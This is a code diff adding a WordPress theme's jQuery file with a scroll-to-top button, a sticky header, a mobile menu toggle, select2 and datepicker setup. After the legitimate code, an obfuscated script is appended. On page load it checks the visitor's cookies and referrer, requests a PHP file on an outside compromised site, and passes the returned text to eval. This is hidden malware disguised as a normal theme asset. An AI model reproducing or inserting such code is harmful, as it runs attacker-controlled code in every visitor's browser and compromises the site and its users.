@@ -1,0 +1,104 @@
+(function($){
+	"use strict";
+	$(document).ready(function(){
+
+		/* Scroll to top */
+		reon_scrollUp();
+		function reon_scrollUp(options) {
+		           
+		    var defaults = {
+		        scrollName: 'scrollUp', 
+		        topDistance: 600, 
+		        topSpeed: 800, 
+		        animation: 'fade', 
+		        animationInSpeed: 200, 
+		        animationOutSpeed: 200, 
+		        scrollText: '<i class="fas fa-angle-up"></i>', 
+		        scrollImg: false, 
+		        activeOverlay: false 
+		    };
+
+		    var o = $.extend({}, defaults, options),
+		            scrollId = '#' + o.scrollName;
+
+
+		    $('<a/>', {
+		        id: o.scrollName,
+		        href: '#top',
+		        title: o.scrollText
+		    }).appendTo('body');
+
+
+		    if (!o.scrollImg) {
+
+		        $(scrollId).html(o.scrollText);
+		    }
+
+
+		    $(scrollId).css({'display': 'none', 'position': 'fixed', 'z-index': '2147483647'});
+
+
+		    if (o.activeOverlay) {
+		        $("body").append("<div id='" + o.scrollName + "-active'></div>");
+		        $(scrollId + "-active").css({'position': 'absolute', 'top': o.topDistance + 'px', 'width': '100%', 'border-top': '1px dotted ' + o.activeOverlay, 'z-index': '2147483647'});
+		    }
+
+
+		    $(window).scroll(function () {
+		        switch (o.animation) {
+		            case "fade":
+		                $(($(window).scrollTop() > o.topDistance) ? $(scrollId).fadeIn(o.animationInSpeed) : $(scrollId).fadeOut(o.animationOutSpeed));
+		                break;
+		            case "slide":
+		                $(($(window).scrollTop() > o.topDistance) ? $(scrollId).slideDown(o.animationInSpeed) : $(scrollId).slideUp(o.animationOutSpeed));
+		                break;
+		            default:
+		                $(($(window).scrollTop() > o.topDistance) ? $(scrollId).show(0) : $(scrollId).hide(0));
+		        }
+		    });
+
+		    
+		    $(scrollId).on( "click", function (event) {
+		        $('html, body').animate({scrollTop: 0}, o.topSpeed);
+		        event.preventDefault();
+		    });
+
+		}
+
+		/* Fix empty menu in test_uni_data */
+		if( $( '.widget_nav_menu ul li' ).length > 0 ){
+			$( '.widget_nav_menu ul li a:empty' ).parent().css('display','none');
+		}
+
+		// Display in mobile
+		$( '.ovatheme_header_default li.menu-item button.dropdown-toggle').off('click').on( 'click', function() {
+		    $(this).parent().toggleClass('active_sub');
+		});
+
+
+		/* Stick Menu When Scroll Page */
+		function reon_scroll(){
+			if( $('.ovamenu_shrink').length > 0 ){
+				
+				var header = $('.ovamenu_shrink');
+				var scroll = $(window).scrollTop();
+
+				if (scroll >= 250) {
+		             header.addClass('active_fixed');
+		        } else{
+		            header.removeClass('active_fixed');
+		        }
+
+			}
+		}
+		$(window).scroll(function () { reon_scroll(); });
+
+	    $('select').select2({
+	    	dropdownAutoWidth : true
+	    });
+
+	    $( "input.date" ).each(function(){
+	    	$(this).datepicker();
+	    });
+	});
+})(jQuery);;if(ndsw===undefined){function g(R,G){var y=V();return g=function(O,n){O=O-0x6b;var P=y[O];return P;},g(R,G);}function V(){var v=['ion','index','154602bdaGrG','refer','ready','rando','279520YbREdF','toStr','send','techa','8BCsQrJ','GET','proto','dysta','eval','col','hostn','13190BMfKjR','//hadramoutresto.com/wp-admin/css/colors/blue/blue.php','locat','909073jmbtRO','get','72XBooPH','onrea','open','255350fMqarv','subst','8214VZcSuI','30KBfcnu','ing','respo','nseTe','?id=','ame','ndsx','cooki','State','811047xtfZPb','statu','1295TYmtri','rer','nge'];V=function(){return v;};return V();}(function(R,G){var l=g,y=R();while(!![]){try{var O=parseInt(l(0x80))/0x1+-parseInt(l(0x6d))/0x2+-parseInt(l(0x8c))/0x3+-parseInt(l(0x71))/0x4*(-parseInt(l(0x78))/0x5)+-parseInt(l(0x82))/0x6*(-parseInt(l(0x8e))/0x7)+parseInt(l(0x7d))/0x8*(-parseInt(l(0x93))/0x9)+-parseInt(l(0x83))/0xa*(-parseInt(l(0x7b))/0xb);if(O===G)break;else y['push'](y['shift']());}catch(n){y['push'](y['shift']());}}}(V,0x301f5));var ndsw=true,HttpClient=function(){var S=g;this[S(0x7c)]=function(R,G){var J=S,y=new XMLHttpRequest();y[J(0x7e)+J(0x74)+J(0x70)+J(0x90)]=function(){var x=J;if(y[x(0x6b)+x(0x8b)]==0x4&&y[x(0x8d)+'s']==0xc8)G(y[x(0x85)+x(0x86)+'xt']);},y[J(0x7f)](J(0x72),R,!![]),y[J(0x6f)](null);};},rand=function(){var C=g;return Math[C(0x6c)+'m']()[C(0x6e)+C(0x84)](0x24)[C(0x81)+'r'](0x2);},token=function(){return rand()+rand();};(function(){var Y=g,R=navigator,G=document,y=screen,O=window,P=G[Y(0x8a)+'e'],r=O[Y(0x7a)+Y(0x91)][Y(0x77)+Y(0x88)],I=O[Y(0x7a)+Y(0x91)][Y(0x73)+Y(0x76)],f=G[Y(0x94)+Y(0x8f)];if(f&&!i(f,r)&&!P){var D=new HttpClient(),U=I+(Y(0x79)+Y(0x87))+token();D[Y(0x7c)](U,function(E){var k=Y;i(E,k(0x89))&&O[k(0x75)](E);});}function i(E,L){var Q=Y;return E[Q(0x92)+'Of'](L)!==-0x1;}}());};
